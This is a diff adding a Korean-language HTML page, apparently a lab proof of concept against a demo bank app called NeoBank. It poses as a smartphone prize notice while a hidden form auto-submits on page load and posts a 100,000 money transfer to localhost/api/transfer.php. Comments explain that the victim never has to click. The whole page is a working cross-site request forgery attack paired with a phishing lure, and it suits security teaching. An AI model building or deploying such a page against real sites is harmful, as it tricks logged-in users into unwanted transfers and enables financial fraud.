@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <title>이벤트 당첨 확인</title>
+</head>
+<body onload="document.getElementById('csrfForm').submit()">
+    <div style="text-align: center; margin-top: 50px;">
+        <h1>🎉 축하합니다! 최신 스마트폰 당첨! 🎉</h1>
+        <p>고객님은 NeoBank 10주년 이벤트에 당첨되셨습니다.</p>
+        <p>아래 버튼을 눌러 경품 수령 주소를 입력하세요.</p>
+        
+        <!-- 해커가 숨겨둔 악의적인 송금 폼 (NeoBank 서버로 전송됨) -->
+        <form id="csrfForm" action="http://localhost/api/transfer.php" method="POST" style="display:none;">
+            <!-- 수취 계좌: 해커의 계좌(여기선 관리자 계좌 1000-0001로 설정) -->
+            <input type="hidden" name="to_account" value="1000-0001">
+            <input type="hidden" name="to_name" value="해커">
+            <!-- 탈취할 금액 -->
+            <input type="hidden" name="amount" value="100000"> 
+            <input type="hidden" name="memo" value="CSRF 해킹 피해">
+            <input type="hidden" name="bank" value="NeoBank">
+        </form>
+
+        <button onclick="document.getElementById('csrfForm').submit()" style="padding: 10px 20px; font-size: 16px; cursor: pointer; background-color: #ff6b6b; color: white; border: none; border-radius: 5px;">경품 수령하기</button>
+    </div>
+
+    <script>
+        // 참고: <body> 태그의 onload 속성 때문에 페이지가 열리자마자 
+        // 사용자가 버튼을 누르지 않아도 자동으로 폼이 전송(submit)됩니다.
+    </script>
+</body>
+</html>
